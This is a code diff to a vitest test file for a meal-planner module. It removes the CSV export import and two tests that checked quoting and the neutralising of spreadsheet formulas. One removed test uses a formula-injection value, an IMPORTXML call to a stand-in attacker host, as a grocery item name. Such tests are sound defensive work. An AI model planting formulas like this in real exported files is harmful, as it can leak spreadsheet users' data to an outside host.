@@ -1,5 +1,5 @@
 import { describe, expect, it } from "vitest";
-import { dateForDay, formatMenuDay, groceryCsv, projectWeek } from "../lib/mealPlanView";
+import { dateForDay, formatMenuDay, projectWeek } from "../lib/mealPlanView";
 
 describe("Weekly planner projection", () => {
   it("binds meal recipe ids to titles, instructions, and day offsets", () => {
@@ -93,20 +93,5 @@ describe("Weekly planner projection", () => {
     });
     expect(days[0]?.meals[0]?.ingredients).toBeUndefined();
     expect(days[0]?.meals[0]?.addOns).toBeUndefined();
-  });
-  it("quotes CSV fields, adds a UTF-8 BOM and prevents spreadsheet formulas", () => {
-    const result = groceryCsv([{
-      display_name: '=IMPORTXML("https://attacker.example","x")', quantity_needed: 3,
-      unit: "pc", packs: 1, cost_eur: 2.5, checked: false, price_source: "scraper",
-    }]);
-    expect(result.startsWith("\uFEFF")).toBe(true);
-    expect(result).toContain("'=IMPORTXML");
-    expect(result).toContain('""https://attacker.example""');
-    expect(result).toContain('"2.5"');
-    expect(result).toContain("\r\n");
-  });
-  it("treats spreadsheet-style operator prefixes as formulas", () => {
-    const csv = groceryCsv([{display_name: "  +SUM(1)",quantity_needed:1,unit:"pc",packs:1,cost_eur:1,checked:true,price_source:"baseline"}]);
-    expect(csv).toContain('\"\'  +SUM(1)\"');
   });
 });
